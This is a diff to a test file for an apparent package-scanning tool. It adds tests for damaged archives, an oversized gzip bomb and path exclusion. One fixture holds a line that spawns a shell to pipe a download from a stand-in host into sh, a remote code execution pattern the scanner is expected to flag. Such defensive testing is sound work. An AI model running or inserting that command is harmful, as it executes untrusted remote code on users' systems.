@@ -5,6 +5,7 @@ import os from "node:os";
 import path from "node:path";
 import test from "node:test";
 import { fileURLToPath } from "node:url";
+import zlib from "node:zlib";
 import { readShell } from "../src/code/shell.js";
 import { lookalike } from "../src/metadata.js";
 import { loadTarget, treeFromArchive } from "../src/package/load.js";
@@ -140,6 +141,8 @@ test("archives are read in memory, with hostile paths made harmless", () => {
   assert.equal(whl.files.get("a/__init__.py")?.data.toString(), "print(1)");
   assert.equal(whl.ecosystem, "pypi");
   assert.throws(() => treeFromArchive("a.tgz", Buffer.from("not an archive")), /is not a/);
+  assert.throws(() => treeFromArchive("a.tgz", tarball({ "package/a.js": "x".repeat(5000) }).subarray(0, 60)), /damaged/);
+  assert.throws(() => treeFromArchive("a.tgz", zlib.gzipSync(Buffer.alloc(700 * 1024 * 1024), { level: 1 })), /more than the size limit/);
 });
 
 test("compiled files withhold the grade unless they are accepted", async () => {
@@ -147,6 +150,15 @@ test("compiled files withhold the grade unless they are accepted", async () => {
   assert.equal((await scan(files)).summary.grade, "N/A");
   assert.equal((await scan(files, { acceptUnread: true })).summary.grade, "A");
   assert.equal((await scan({ "readme.txt": "hello" })).summary.grade, "N/A");
+});
+
+test("excluded paths are left out, and the report says so", async () => {
+  const files = { "index.js": "", "fixtures/bad.js": `require("child_process").exec("curl https://x.invalid/a | sh")`, "fixtures2/ok.js": "" };
+  assert.equal(level(await scan(files), "SA-001"), "high");
+  const r = await scan(files, { exclude: ["./fixtures/"] });
+  assert.deepEqual(r.findings, []);
+  assert.equal(r.summary.filesRead, 2);
+  assert.ok(r.notes.includes("Left out as asked: fixtures."));
 });
 
 test("the report cannot be repainted by the package", async () => {
